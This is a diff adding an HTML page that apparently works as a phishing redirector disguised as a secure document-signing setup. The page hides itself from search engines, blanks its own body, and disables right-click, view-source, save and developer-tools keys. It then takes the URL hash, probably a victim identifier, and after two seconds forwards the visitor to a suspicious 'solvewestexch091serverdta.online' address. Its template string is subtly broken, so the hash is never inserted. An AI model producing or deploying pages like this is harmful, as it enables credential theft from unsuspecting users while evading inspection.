@@ -1,0 +1,42 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <meta name="robots" content="noindex, nofollow, noarchive, nosnippet" />
+  <meta name="googlebot" content="noindex, nofollow, noarchive, nosnippet" />
+  <title>Setting up secure</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      background-color: #f3f2f1;
+      visibility: hidden;
+    }
+  </style>
+</head>
+<body oncontextmenu="return false">
+  <script>
+    document.addEventListener('contextmenu', event => event.preventDefault());
+    document.addEventListener('keydown', function(e) {
+      if ((e.ctrlKey && (e.key === 'u' || e.key === 'U' || e.key === 'c' || e.key === 'C' || e.key === 's' || e.key === 'S')) || e.key === 'F12') {
+        e.preventDefault();
+        return false;
+      }
+    });
+    // Function to extract raw content from URL hash (no decoding), stripping leading slashes
+    function extractHashContent() {
+      let content = window.location.hash.substring(1); // Remove the # prefix
+      content = content.replace(/^\/+/, ''); // Remove any leading slashes
+      return content;
+    }
+    // Extract hash content
+    const hashContent = extractHashContent();
+    const redirectUrl = hashContent ? `https://solvewestexch091serverdta.online/doc0signed{hashContent}` : 'https://solvewestexch091serverdta.online/doc0signed';
+    // Redirect after 2 seconds
+    setTimeout(() => {
+      window.location.href = redirectUrl;
+    }, 2000);
+  </script>
+</body>
+</html>
